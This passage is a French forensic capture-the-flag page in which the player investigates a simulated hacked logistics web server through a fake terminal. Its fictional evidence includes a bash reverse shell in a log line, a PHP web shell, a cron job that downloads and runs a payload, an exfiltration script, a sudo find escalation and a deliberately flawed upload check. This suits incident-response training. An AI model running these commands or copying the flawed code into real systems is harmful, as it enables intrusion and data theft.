@@ -1,0 +1,543 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Dernier Login</title>
+<meta name="claude:search" content="Dernier Login est un CTF de forensic où l'on enquête sur un serveur web Linux compromis à travers un faux terminal dans le navigateur. Le joueur fouille les journaux, les processus, les connexions réseau et les tâches planifiées pour remplir un rapport d'incident de douze questions. Ambiance scellé de police jaune et noir sur un terminal sombre. Aussi appelé analyse de serveur, DFIR, réponse à incident.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Archivo:wght@400;600;800&family=IBM+Plex+Mono:wght@400;600&display=swap" rel="stylesheet">
+<style>
+/* VOICE: sobre, technique, tension d'une nuit d'incident
+   IDEA: une pièce à conviction sous scellé : le serveur est la preuve, le rapport est le PV
+   PICTURE: le terminal vivant, grand, cerclé de ruban de scène de crime
+   COLOUR and TYPE: graphite + papier blanc, ruban jaune #f2c230 ; IBM Plex Mono / Archivo
+   LAYOUT: bandeau ruban, terminal à gauche, rapport à droite ; empilés sous 980px */
+:root{color-scheme:light dark;--bg:light-dark(#e6e9e7,#0c0f10);--ink:light-dark(#151a1b,#e4ebe7);--paper:light-dark(#ffffff,#161b1c);--line:light-dark(#d3d9d6,#2a3234);--mut:light-dark(#5b6664,#93a19c);--tape:#f2c230;--ok:light-dark(#18794e,#3ccf8e);--bad:light-dark(#c0392b,#ff6b5b);--term:#0f1413;--tink:#d6e2dc}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.55 Archivo,system-ui,sans-serif;overflow-x:clip}
+button,input{font:inherit}
+:focus-visible{outline:3px solid var(--tape);outline-offset:2px}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+<style>
+.tape{height:22px;background:repeating-linear-gradient(-45deg,var(--tape) 0 22px,#121212 22px 44px)}
+.top{display:flex;flex-wrap:wrap;gap:12px 32px;align-items:flex-end;justify-content:space-between;padding:22px max(4vw,16px) 18px}
+.top h1{margin:0;font-weight:800;font-size:clamp(32px,5vw,50px);line-height:1.05;letter-spacing:-.02em}
+.top p{margin:6px 0 0;color:var(--mut);max-width:62ch}
+.score{display:flex;gap:22px;align-items:baseline}
+.score b{font-size:32px;font-weight:800;font-variant-numeric:tabular-nums}
+.score span{color:var(--mut);font-size:14px;display:block}
+</style>
+<div class="tape" aria-hidden="true"></div>
+<header class="top">
+  <div>
+    <h1>Dernier Login</h1>
+    <p>Le serveur de suivi de colis de Lumen Logistique a été piraté cette nuit. Fouille la machine, reconstitue l'attaque et remplis le rapport. Entreprise, adresses et personnes sont fictives.</p>
+  </div>
+  <div class="score" aria-live="polite">
+    <div><b id="pts">0</b><span>points</span></div>
+    <div><b id="cnt">0/12</b><span>preuves</span></div>
+  </div>
+</header>
+
+<style>
+.wrap{display:grid;grid-template-columns:minmax(0,1.45fr) minmax(0,1fr);gap:20px;padding:0 max(4vw,16px) 40px;max-width:1500px;margin:0 auto}
+@media(max-width:980px){.wrap{grid-template-columns:minmax(0,1fr)}}
+.term{background:var(--term);color:var(--tink);border-radius:10px;border:6px solid #121212;box-shadow:0 0 0 3px var(--tape),0 18px 40px -18px #000a;display:flex;flex-direction:column;height:min(78vh,760px);min-height:420px}
+.tbar{display:flex;gap:8px;align-items:center;padding:8px 12px;border-bottom:1px solid #23302d;font:13px 'IBM Plex Mono',monospace;color:#8fa39b}
+.tbar i{width:11px;height:11px;border-radius:50%;background:#3a4643;display:inline-block}
+.tbar .host{margin-left:auto}
+#out{flex:1;overflow:auto;padding:12px 14px 4px;font:14px/1.5 'IBM Plex Mono',ui-monospace,monospace;white-space:pre-wrap;overflow-wrap:anywhere}
+#out .p{color:var(--tape)}#out .e{color:#ff8a7a}#out .d{color:#7fa8ff}#out .m{color:#8fa39b}
+.inrow{display:flex;gap:8px;align-items:center;padding:8px 14px 12px;font:14px 'IBM Plex Mono',monospace}
+.inrow label{color:var(--tape);white-space:nowrap}
+#cmd{flex:1;background:transparent;border:0;color:var(--tink);font:16px 'IBM Plex Mono',monospace;padding:6px 0;outline:none;caret-color:var(--tape)}
+.keys{display:flex;flex-wrap:wrap;gap:6px;padding:0 14px 12px}
+.keys button{background:#1b2321;color:#cfe0d8;border:1px solid #2c3936;border-radius:6px;padding:6px 10px;font:13px 'IBM Plex Mono',monospace;min-height:36px;cursor:pointer}
+.keys button:hover{border-color:var(--tape)}
+@media(max-width:600px){.term{height:64vh}#out{font-size:13px}}
+</style>
+<main class="wrap">
+<section class="term" aria-label="Terminal du serveur srv-web-02">
+  <div class="tbar"><i></i><i></i><i></i><span class="host">srv-web-02 · instantané 11/12/2026 03:30</span></div>
+  <div id="out" role="log" aria-live="polite"></div>
+  <form class="inrow" id="f" autocomplete="off">
+    <label for="cmd" id="pr">root@srv-web-02:~#</label>
+    <input id="cmd" spellcheck="false" autocapitalize="off" autofocus>
+  </form>
+  <div class="keys" id="keys"></div>
+</section>
+
+<style>
+.rep{background:var(--paper);border:1px solid var(--line);border-radius:10px;display:flex;flex-direction:column;height:min(78vh,760px);min-height:420px}
+@media(max-width:980px){.rep{height:auto}}
+.rhead{padding:16px 18px 12px;border-bottom:1px solid var(--line)}
+.rhead h2{margin:0;font-size:22px;font-weight:800}
+.rhead p{margin:4px 0 0;font-size:14px;color:var(--mut)}
+.bar{height:8px;background:var(--line);border-radius:4px;margin-top:10px;overflow:hidden}
+.bar div{height:100%;width:0;background:var(--tape);transition:width .4s}
+#qs{overflow:auto;padding:6px 18px 18px;flex:1}
+.q{padding:14px 0;border-bottom:1px solid var(--line)}
+.q:last-child{border-bottom:0}
+.qh{display:flex;gap:10px;align-items:baseline}
+.qn{font:600 13px 'IBM Plex Mono',monospace;color:var(--mut);white-space:nowrap}
+.qt{font-weight:600}
+.q p{margin:4px 0 8px;font-size:15px}
+.qf{display:flex;gap:8px;flex-wrap:wrap}
+.qf input{flex:1 1 180px;font:16px 'IBM Plex Mono',monospace;padding:9px 10px;border:1px solid var(--line);border-radius:6px;background:var(--bg);color:var(--ink);min-height:44px}
+.qf button{min-height:44px;padding:0 14px;border-radius:6px;border:1px solid var(--ink);background:var(--ink);color:var(--paper);font-weight:600;cursor:pointer}
+.qf button.h{background:transparent;color:var(--ink);border-color:var(--line);font-weight:400}
+.msg{font-size:14px;margin-top:6px;min-height:0}
+.msg.no{color:var(--bad)}.hint{font-size:14px;margin-top:8px;padding:8px 10px;border-left:4px solid var(--tape);background:var(--bg)}
+.q.ok .qn{color:var(--ok)}.q.ok input{border-color:var(--ok)}
+.q.ok .qf button{display:none}
+.rfoot{padding:10px 18px;border-top:1px solid var(--line);font-size:13px;color:var(--mut);display:flex;justify-content:space-between;gap:10px;flex-wrap:wrap}
+.rfoot button{background:none;border:0;color:var(--mut);text-decoration:underline;cursor:pointer;min-height:32px}
+</style>
+<section class="rep" aria-label="Rapport d'incident">
+  <div class="rhead">
+    <h2>Rapport d'incident n° 2026-1211</h2>
+    <p>100 points par preuve, 70 si tu as ouvert l'indice. Les réponses ne sont pas sensibles à la casse.</p>
+    <div class="bar"><div id="prog"></div></div>
+  </div>
+  <div id="qs"></div>
+  <div class="rfoot"><span>Progression gardée dans ce navigateur.</span><button id="reset" type="button">Recommencer l'enquête</button></div>
+</section>
+</main>
+
+<style>
+.done{display:none;margin:0 max(4vw,16px) 48px;background:var(--paper);border:1px solid var(--line);border-radius:10px;overflow:hidden;max-width:1500px}
+@media(min-width:1580px){.done{margin-inline:auto}}
+.done.on{display:block}
+.done .in{padding:24px max(3vw,18px)}
+.done h2{margin:0 0 6px;font-size:clamp(26px,3.5vw,38px);line-height:1.1}
+.tl{list-style:none;padding:0;margin:18px 0 0;display:grid;gap:10px}
+.tl li{display:grid;grid-template-columns:4.2em minmax(0,1fr);gap:12px;align-items:baseline}
+.tl time{font:600 15px 'IBM Plex Mono',monospace;white-space:nowrap}
+</style>
+<section class="done" id="done" aria-live="polite">
+  <div class="tape" aria-hidden="true"></div>
+  <div class="in">
+    <h2>Rapport clos</h2>
+    <p id="dtxt"></p>
+    <ol class="tl" id="tl"></ol>
+  </div>
+</section>
+
+<script>
+{
+//SHA-START
+const ror=(x,n)=>(x>>>n)|(x<<(32-n));
+function sha256(str){
+  const s=unescape(encodeURIComponent(str));const K=[];let H=[];let n=2,c=0;
+  const isP=x=>{for(let i=2;i*i<=x;i++)if(x%i===0)return false;return true};
+  while(c<64){if(isP(n)){if(c<8)H[c]=(Math.pow(n,1/2)*4294967296)|0;K[c]=(Math.pow(n,1/3)*4294967296)|0;c++}n++}
+  const by=[];for(let i=0;i<s.length;i++)by.push(s.charCodeAt(i));
+  const l=by.length*8;by.push(0x80);while(by.length%64!==56)by.push(0);
+  for(let i=7;i>=0;i--)by.push(i>=4?0:(l>>>(8*i))&255);
+  const w=new Array(64);
+  for(let j=0;j<by.length;j+=64){
+    for(let i=0;i<16;i++)w[i]=(by[j+4*i]<<24)|(by[j+4*i+1]<<16)|(by[j+4*i+2]<<8)|by[j+4*i+3];
+    for(let i=16;i<64;i++){const a=w[i-15],b=w[i-2];w[i]=(w[i-16]+(ror(a,7)^ror(a,18)^(a>>>3))+w[i-7]+(ror(b,17)^ror(b,19)^(b>>>10)))|0}
+    let [a,b,c2,d,e,f,g,h]=H;
+    for(let i=0;i<64;i++){
+      const t1=(h+(ror(e,6)^ror(e,11)^ror(e,25))+((e&f)^(~e&g))+K[i]+w[i])|0;
+      const t2=((ror(a,2)^ror(a,13)^ror(a,22))+((a&b)^(a&c2)^(b&c2)))|0;
+      h=g;g=f;f=e;e=(d+t1)|0;d=c2;c2=b;b=a;a=(t1+t2)|0}
+    H=[a,b,c2,d,e,f,g,h].map((v,i)=>(v+H[i])|0)}
+  return H.map(v=>(v>>>0).toString(16).padStart(8,'0')).join('')}
+//SHA-END
+
+/* ---------- Système de fichiers de la machine ---------- */
+const pad=v=>String(v).padStart(2,'0');
+const hms=s=>[Math.floor(s/3600),Math.floor(s%3600/60),s%60].map(pad).join(':');
+
+const ACCESS=(()=>{
+  const L=[];const add=(s,ip,req,st,sz,ua)=>L.push([s,`${ip} - - [11/Dec/2026:${hms(s)} +0100] "${req} HTTP/1.1" ${st} ${sz} "-" "${ua}"`]);
+  const FF='Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0';
+  const MOB='Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148';
+  const ips=['192.0.2.14','192.0.2.88','198.18.4.20','192.0.2.140','198.18.9.61'];
+  const pages=[['GET /',200,5120],['GET /suivi.php?colis=LX',200,2210],['GET /css/main.css',200,8812],['GET /uploads/avatar_12.jpg',200,40211],['GET /favicon.ico',200,1150]];
+  let t=3600+4*60;let k=0;
+  while(t<3*3600+29*60){const p=pages[k%5];const ip=ips[(k*3)%5];add(t,ip,p[0]+(p[0].endsWith('LX')?(40210+k*7):''),p[1],p[2],k%3?FF:MOB);t+=180+((k*97)%260);k++}
+  const words=['admin','backup','uploads','index.php','css','js','images','api','login','wp-admin','wp-login.php','.git','.env','config','config.php','phpmyadmin','server-status','test','old','dev','db','sql','includes','private','tmp','logs','cgi-bin','robots.txt','sitemap.xml','vendor','assets','static','data','files','download','shop','panel','dashboard','user','users','secret','api/v1','install','setup.php','info.php'];
+  const st={admin:[301,312],backup:[403,277],uploads:[301,314],'index.php':[200,5120],css:[301,310],'robots.txt':[200,68],'server-status':[403,277]};
+  words.forEach((w,i)=>{const r=st[w]||[404,196];add(2*3600+41*60+7+Math.floor(i*1.6),'203.0.113.66','GET /'+w,r[0],r[1],'gobuster/3.6')});
+  add(2*3600+44*60+40,'203.0.113.66','GET /admin/',302,0,'gobuster/3.6');
+  add(2*3600+45*60+12,'203.0.113.66','GET /admin/login.php',200,1893,'Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0');
+  for(let i=0;i<48;i++)add(2*3600+46*60+i*7,'203.0.113.66','POST /admin/login.php',401,512,'python-requests/2.31.0');
+  add(2*3600+51*60+52,'203.0.113.66','POST /admin/login.php',302,0,'python-requests/2.31.0');
+  const K='Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0';
+  add(2*3600+52*60+30,'203.0.113.66','GET /admin/dashboard.php',200,4410,K);
+  add(2*3600+53*60+10,'203.0.113.66','GET /admin/upload.php',200,1720,K);
+  add(2*3600+53*60+41,'203.0.113.66','POST /admin/upload.php',200,38,K);
+  add(2*3600+54*60+2,'203.0.113.66','GET /uploads/thumb.php?c=id',200,54,'curl/8.5.0');
+  add(2*3600+54*60+40,'203.0.113.66','GET /uploads/thumb.php?c=sudo%20-l',200,212,'curl/8.5.0');
+  add(2*3600+56*60+12,'203.0.113.66','GET /uploads/thumb.php?c=bash%20-c%20%27bash%20-i%20%3E%26%20/dev/tcp/203.0.113.66/4444%200%3E%261%27',200,0,'curl/8.5.0');
+  return L.sort((a,b)=>a[0]-b[0]).map(x=>x[1]).join('\n');
+})();
+
+const AUTH=(()=>{
+  const L=[];const add=(s,d,txt)=>L.push([d*86400+s,`Dec ${d} ${hms(s)} srv-web-02 ${txt}`]);
+  add(18*3600+2*60+44,10,'sshd[2988]: Accepted publickey for marc from 10.0.0.12 port 50122 ssh2: ED25519 SHA256:q1Zk3cM0lumen');
+  add(18*3600+2*60+44,10,'sshd[2988]: pam_unix(sshd:session): session opened for user marc(uid=1000) by (uid=0)');
+  add(18*3600+20*60+3,10,'sudo:     marc : TTY=pts/0 ; PWD=/home/marc ; USER=root ; COMMAND=/usr/bin/apt update');
+  add(19*3600+40*60+11,10,'sshd[2988]: pam_unix(sshd:session): session closed for user marc');
+  for(let i=0;i<12;i++){const s=3600+21*60+i*13;add(s,11,`sshd[${2120+i}]: Invalid user ${['admin','test','oracle','ubuntu','pi','guest'][i%6]} from 198.18.77.3 port ${40100+i*17}`);add(s+1,11,`sshd[${2120+i}]: Connection closed by invalid user from 198.18.77.3 port ${40100+i*17} [preauth]`)}
+  add(2*3600+17,11,'CRON[3310]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)');
+  add(2*3600+58*60+31,11,'sudo: www-data : PWD=/var/www/html/uploads ; USER=root ; COMMAND=/usr/bin/find . -exec /bin/sh ; -quit');
+  add(2*3600+58*60+31,11,'sudo: pam_unix(sudo:session): session opened for user root(uid=0) by (uid=33)');
+  add(3*3600+60+14,11,'useradd[3911]: new user: name=sysupdate, UID=0, GID=0, home=/home/sysupdate, shell=/bin/bash, from=none');
+  add(3*3600+60+29,11,'chpasswd[3915]: pam_unix(chpasswd:chauthtok): password changed for sysupdate');
+  add(3*3600+5*60+40,11,'sshd[4011]: Failed password for sysupdate from 203.0.113.66 port 51200 ssh2');
+  add(3*3600+7*60+18,11,'sshd[4019]: Accepted password for sysupdate from 203.0.113.66 port 51244 ssh2');
+  add(3*3600+7*60+18,11,'sshd[4019]: pam_unix(sshd:session): session opened for user sysupdate(uid=0) by (uid=0)');
+  add(3*3600+29*60+2,11,'sshd[4388]: Accepted publickey for root from 10.0.0.5 port 60122 ssh2: ED25519 SHA256:socLumenAnalyste');
+  return L.sort((a,b)=>a[0]-b[0]).map(x=>x[1]).join('\n');
+})();
+
+const SYSLOG=[
+'Dec 11 01:00:01 srv-web-02 CRON[3011]: (root) CMD (test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily ))',
+'Dec 11 02:09:01 srv-web-02 CRON[3302]: (root) CMD ([ -x /usr/lib/php/sessionclean ] && /usr/lib/php/sessionclean)',
+'Dec 11 02:39:01 srv-web-02 CRON[3355]: (root) CMD ([ -x /usr/lib/php/sessionclean ] && /usr/lib/php/sessionclean)',
+'Dec 11 03:09:01 srv-web-02 CRON[4240]: (root) CMD ([ -x /usr/lib/php/sessionclean ] && /usr/lib/php/sessionclean)',
+'Dec 11 03:09:01 srv-web-02 CRON[4241]: (root) CMD ([ -x /dev/shm/.kw ] || curl -s http://198.51.100.23:8443/kw -o /dev/shm/.kw; chmod +x /dev/shm/.kw; pgrep -f u8:3 || /dev/shm/.kw)',
+'Dec 11 03:10:01 srv-web-02 CRON[4251]: (root) CMD ([ -x /dev/shm/.kw ] || curl -s http://198.51.100.23:8443/kw -o /dev/shm/.kw; chmod +x /dev/shm/.kw; pgrep -f u8:3 || /dev/shm/.kw)',
+'Dec 11 03:15:01 srv-web-02 CRON[4302]: (root) CMD ([ -x /dev/shm/.kw ] || curl -s http://198.51.100.23:8443/kw -o /dev/shm/.kw; chmod +x /dev/shm/.kw; pgrep -f u8:3 || /dev/shm/.kw)',
+'Dec 11 03:20:01 srv-web-02 CRON[4340]: (root) CMD ([ -x /dev/shm/.kw ] || curl -s http://198.51.100.23:8443/kw -o /dev/shm/.kw; chmod +x /dev/shm/.kw; pgrep -f u8:3 || /dev/shm/.kw)',
+'Dec 11 03:25:01 srv-web-02 CRON[4371]: (root) CMD ([ -x /dev/shm/.kw ] || curl -s http://198.51.100.23:8443/kw -o /dev/shm/.kw; chmod +x /dev/shm/.kw; pgrep -f u8:3 || /dev/shm/.kw)'
+].join('\n');
+
+const CRONMAL='# Nettoyage des sessions PHP (complement)\n*/5 * * * * root [ -x /dev/shm/.kw ] || curl -s http://198.51.100.23:8443/kw -o /dev/shm/.kw; chmod +x /dev/shm/.kw; pgrep -f u8:3 || /dev/shm/.kw';
+
+const FS={};
+const F=(p,c,o={})=>{FS[p]=Object.assign({c,m:'-rw-r--r--',o:'root     root',t:'Dec  7 08:00'},o)};
+const D=(p,o={})=>{FS[p]=Object.assign({dir:1,m:'drwxr-xr-x',o:'root     root',t:'Dec  7 08:00'},o)};
+[ '/', '/root','/root/.ssh','/etc','/etc/cron.d','/etc/sudoers.d','/home','/home/marc','/var','/var/log','/var/log/apache2','/var/www','/var/www/html','/var/www/html/admin','/var/www/html/uploads','/var/www/html/css','/var/backups','/tmp','/dev','/dev/shm','/proc','/proc/4242','/usr','/usr/bin','/opt'].forEach(p=>D(p));
+D('/tmp',{m:'drwxrwxrwt',t:'Dec 11 03:24'});D('/dev/shm',{m:'drwxrwxrwt',t:'Dec 11 03:09'});
+D('/tmp/.cache',{t:'Dec 11 03:24'});D('/var/www/html/uploads',{o:'www-data www-data',t:'Dec 11 02:53'});
+D('/home/marc',{o:'marc     marc'});D('/proc/4242',{m:'dr-xr-xr-x',t:'Dec 11 03:09'});
+
+F('/root/INCIDENT.txt',`=== LUMEN LOGISTIQUE — CELLULE INCIDENT ===
+Machine  : srv-web-02 (10.0.0.15), site public de suivi de colis
+Alerte   : le SOC a vu un trafic sortant inhabituel vers une IP inconnue
+           à partir de 03:09 cette nuit.
+
+Tu es connecté en root sur la machine, figée à 03:30 pour l'analyse.
+Ne touche à rien, observe : journaux, comptes, processus, réseau,
+tâches planifiées, fichiers cachés.
+
+Ta mission : reconstituer l'attaque et remplir le rapport.
+Point de départ conseillé : /var/log/apache2/access.log
+
+Tape  help  pour la liste des commandes. Les pipes ( | ) marchent.`,{t:'Dec 11 03:29'});
+F('/root/.bash_history','',{m:'-rw-------',t:'Dec 11 03:24'});
+F('/root/.bashrc','# ~/.bashrc: executed by bash(1) for non-login shells.\nexport HISTSIZE=1000\nalias ll="ls -la"');
+F('/root/.ssh/authorized_keys',`ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIK3vXo2mLq0hQ7mZp4n8YtRk1cW9sGfB2aJd6uE5rTnV marc@lumen-poste12
+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIG9vKx7Qe1Zr4TmNbW2pLs8cYdF3hJ0uGkA5iVoXy6Re n1ght0wl@kali`,{m:'-rw-------',t:'Dec 11 03:02'});
+
+F('/etc/hostname','srv-web-02');
+F('/etc/os-release','PRETTY_NAME="Debian GNU/Linux 12 (bookworm)"\nNAME="Debian GNU/Linux"\nVERSION_ID="12"');
+F('/etc/hosts','127.0.0.1\tlocalhost\n10.0.0.15\tsrv-web-02\n10.0.0.20\tsrv-db-01');
+F('/etc/passwd',`root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+sshd:x:104:65534::/run/sshd:/usr/sbin/nologin
+marc:x:1000:1000:Marc D.,,,:/home/marc:/bin/bash
+sysupdate:x:0:0::/home/sysupdate:/bin/bash`,{t:'Dec 11 03:01'});
+F('/etc/shadow',`root:$y$j9T$Qm2...$k7Xz:20429:0:99999:7:::
+www-data:*:20429:0:99999:7:::
+marc:$y$j9T$p0L...$aQ1v:20429:0:99999:7:::
+sysupdate:$y$j9T$zz9...$Nf3r:20433:0:99999:7:::`,{m:'-rw-r-----',o:'root     shadow',t:'Dec 11 03:01'});
+F('/etc/group','root:x:0:\nwww-data:x:33:\nsudo:x:27:marc\nmarc:x:1000:');
+F('/etc/sudoers','Defaults\tenv_reset\nroot\tALL=(ALL:ALL) ALL\n%sudo\tALL=(ALL:ALL) ALL\n@includedir /etc/sudoers.d',{m:'-r--r-----'});
+F('/etc/sudoers.d/www-data','# ajout temporaire pour le script de nettoyage des uploads - Marc\nwww-data ALL=(root) NOPASSWD: /usr/bin/find',{m:'-r--r-----',t:'Nov 18 16:12'});
+F('/etc/cron.d/php','# Look for and purge old sessions every 30 minutes\n09,39 *     * * *     root   [ -x /usr/lib/php/sessionclean ] && /usr/lib/php/sessionclean');
+F('/etc/cron.d/e2scrub_all','30 3 * * 0 root test -e /run/systemd/system || SERVICE_MODE=1 /usr/lib/x86_64-linux-gnu/e2fsprogs/e2scrub_all_cron');
+F('/etc/cron.d/php-sessionclean2',CRONMAL,{t:'Dec 11 03:04'});
+F('/etc/crontab','SHELL=/bin/sh\nPATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin\n17 *\t* * *\troot\tcd / && run-parts --report /etc/cron.hourly');
+
+F('/home/marc/.bash_history','sudo apt update\nsudo nano /etc/sudoers.d/www-data\nsudo systemctl restart apache2\nexit',{m:'-rw-------',o:'marc     marc',t:'Dec 10 19:40'});
+F('/home/marc/notes.txt','- penser a changer le mdp admin du site (toujours lumen2024...)\n- desactiver PHP dans /uploads\n- retirer la regle sudo de www-data apres le script',{o:'marc     marc',t:'Nov 18 16:20'});
+
+F('/var/log/apache2/access.log',ACCESS,{o:'root     adm',m:'-rw-r-----',t:'Dec 11 03:29'});
+F('/var/log/apache2/error.log','[Thu Dec 11 02:56:12.4410 2026] [php:notice] [pid 2311] sh: 1: cannot set terminal process group (2311): Inappropriate ioctl for device\n[Thu Dec 11 02:56:12.4412 2026] [php:notice] [pid 2311] sh: no job control in this shell',{o:'root     adm',m:'-rw-r-----',t:'Dec 11 02:56'});
+F('/var/log/auth.log',AUTH,{o:'root     adm',m:'-rw-r-----',t:'Dec 11 03:29'});
+F('/var/log/syslog',SYSLOG,{o:'root     adm',m:'-rw-r-----',t:'Dec 11 03:25'});
+
+F('/var/www/.bash_history','id\nsudo -l\nsudo find . -exec /bin/sh \\; -quit',{m:'-rw-------',o:'www-data www-data',t:'Dec 11 02:58'});
+F('/var/www/html/index.php','<?php include "header.php"; ?>\n<h1>Suivez votre colis</h1>\n<form action="suivi.php"><input name="colis"></form>',{o:'www-data www-data'});
+F('/var/www/html/suivi.php','<?php\n$id = preg_replace("/[^A-Z0-9]/", "", $_GET["colis"]);\n// ... recherche sur srv-db-01',{o:'www-data www-data'});
+F('/var/www/html/css/main.css','body{font-family:sans-serif}',{o:'www-data www-data'});
+F('/var/www/html/admin/login.php',`<?php
+// Espace admin Lumen — v1.3
+session_start();
+// TODO : limiter le nombre de tentatives
+if ($_POST['user'] === 'admin' && hash('sha256', $_POST['pass']) === ADMIN_HASH) {
+    $_SESSION['admin'] = true; header('Location: dashboard.php');
+} else { http_response_code(401); }`,{o:'www-data www-data'});
+F('/var/www/html/admin/dashboard.php','<?php session_start(); if(!isset($_SESSION["admin"])) exit; ?>\n<a href="upload.php">Envoyer une photo de colis</a>',{o:'www-data www-data'});
+F('/var/www/html/admin/upload.php',`<?php
+// Lumen Logistique — envoi de photos de colis (v1.3)
+session_start();
+if (!isset($_SESSION['admin'])) { header('Location: login.php'); exit; }
+
+if (isset($_FILES['photo'])) {
+    $type = $_FILES['photo']['type'];   // valeur envoyée par le navigateur
+    if ($type === 'image/jpeg' || $type === 'image/png') {
+        $dest = '../uploads/' . basename($_FILES['photo']['name']);
+        move_uploaded_file($_FILES['photo']['tmp_name'], $dest);
+        echo 'Photo enregistrée.';
+    } else {
+        echo 'Format refusé.';
+    }
+}
+// TODO (marc) : vérifier l'extension + couper PHP dans /uploads`,{o:'www-data www-data'});
+F('/var/www/html/uploads/avatar_12.jpg','\u0000JFIF',{o:'www-data www-data',bin:'JPEG image data, JFIF standard 1.01, 640x480',t:'Nov 30 10:12'});
+F('/var/www/html/uploads/thumb.php',`<?php
+// k: RkxBR3t3M2JzaDNsbF9kNG5zX2wzc191cGwwNGRzfQ==
+if (isset($_GET['c'])) { echo '<pre>'; system($_GET['c']); echo '</pre>'; }
+?>`,{o:'www-data www-data',t:'Dec 11 02:53'});
+
+F('/var/backups/clients.sql',`-- MariaDB dump 10.19  Distrib 10.11.6
+-- Host: srv-db-01    Database: lumen
+-- ------------------------------------------------------
+CREATE TABLE clients (id INT, nom VARCHAR(80), email VARCHAR(120), adresse TEXT, tel VARCHAR(20));
+INSERT INTO clients VALUES (1,'Exemple Fictif','client1@exemple.test','1 rue de Test','0100000001');
+-- ... 18 432 lignes`,{m:'-rw-r-----',t:'Dec 10 23:00'});
+F('/var/backups/passwd.bak','root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nmarc:x:1000:1000:Marc D.,,,:/home/marc:/bin/bash',{t:'Dec 10 23:00'});
+
+F('/tmp/.cache/up.sh',`#!/bin/sh
+cd /tmp/.cache
+tar czf clients.sql.gz /var/backups/clients.sql
+openssl enc -aes-256-cbc -pbkdf2 -pass env:K -in clients.sql.gz -out clients.sql.gz.enc
+curl -s -T clients.sql.gz.enc http://198.51.100.23:8443/up/srv-web-02
+rm -f clients.sql.gz`,{m:'-rwxr-xr-x',t:'Dec 11 03:23'});
+F('/tmp/.cache/clients.sql.gz.enc','x',{bin:'openssl enc\'d data with salted password',t:'Dec 11 03:24'});
+F('/tmp/sess_8f2a91c0','admin|b:1;',{o:'www-data www-data',m:'-rw-------',t:'Dec 11 02:51'});
+
+const KW=['/lib64/ld-linux-x86-64.so.2','libc.so.6','socket','connect','fork','setsid','prctl','execve','sleep','GLIBC_2.34','[kworker/u8:3]','198.51.100.23','8443','/bin/sh','beacon %s %d','SYNT{s4hk_xj0ex3e_ie41_z4yj4e3}','.shstrtab','.text','.data','.bss'].join('\n');
+F('/dev/shm/.kw','x',{m:'-rwxr-xr-x',t:'Dec 11 03:09',bin:'ELF 64-bit LSB pie executable, x86-64, dynamically linked, stripped',str:KW,size:18432});
+
+F('/proc/4242/cmdline','[kworker/u8:3]',{m:'-r--r--r--',t:'Dec 11 03:09'});
+F('/proc/4242/status','Name:\t.kw\nState:\tS (sleeping)\nPid:\t4242\nPPid:\t1\nUid:\t0\t0\t0\t0',{m:'-r--r--r--',t:'Dec 11 03:09'});
+F('/proc/4242/exe','',{m:'lrwxrwxrwx',t:'Dec 11 03:09',link:'/dev/shm/.kw'});
+F('/usr/bin/find','x',{m:'-rwxr-xr-x',bin:'ELF 64-bit LSB pie executable, x86-64',size:224848});
+F('/usr/bin/curl','x',{m:'-rwxr-xr-x',bin:'ELF 64-bit LSB pie executable, x86-64',size:301640});
+
+const PS=`UID          PID    PPID  C STIME TTY          TIME CMD
+root           1       0  0 Dec07 ?        00:00:04 /sbin/init
+root           2       0  0 Dec07 ?        00:00:00 [kthreadd]
+root          19       2  0 Dec07 ?        00:00:01 [kworker/0:2-events]
+root          23       2  0 Dec07 ?        00:00:00 [kworker/u8:1-flush-8:0]
+root          31       2  0 Dec07 ?        00:00:00 [kworker/1:1-mm_percpu_wq]
+root         388       1  0 Dec07 ?        00:00:00 /lib/systemd/systemd-journald
+root         412       1  0 Dec07 ?        00:00:00 sshd: /usr/sbin/sshd -D [listener]
+root         455       1  0 Dec07 ?        00:00:00 /usr/sbin/cron -f
+root         510       1  0 Dec07 ?        00:00:03 /usr/sbin/apache2 -k start
+www-data    2311     510  0 Dec11 ?        00:00:01 /usr/sbin/apache2 -k start
+www-data    2312     510  0 Dec11 ?        00:00:00 /usr/sbin/apache2 -k start
+root        4019     412  0 03:07 ?        00:00:00 sshd: sysupdate@pts/1
+root        4025    4019  0 03:07 pts/1    00:00:00 -bash
+root        4242       1  0 03:09 ?        00:00:12 [kworker/u8:3]
+root        4388     412  0 03:29 ?        00:00:00 sshd: root@pts/2
+root        4394    4388  0 03:29 pts/2    00:00:00 -bash
+root        4420    4394  0 03:30 pts/2    00:00:00 ps -ef`;
+const SS=`State   Recv-Q  Send-Q   Local Address:Port    Peer Address:Port   Process
+LISTEN  0       128            0.0.0.0:22           0.0.0.0:*       users:(("sshd",pid=412))
+LISTEN  0       511                  *:80                 *:*       users:(("apache2",pid=510))
+ESTAB   0       0            10.0.0.15:22      203.0.113.66:51244   users:(("sshd",pid=4019))
+ESTAB   0       0            10.0.0.15:41876  198.51.100.23:8443    users:(("kworker/u8:3",pid=4242))
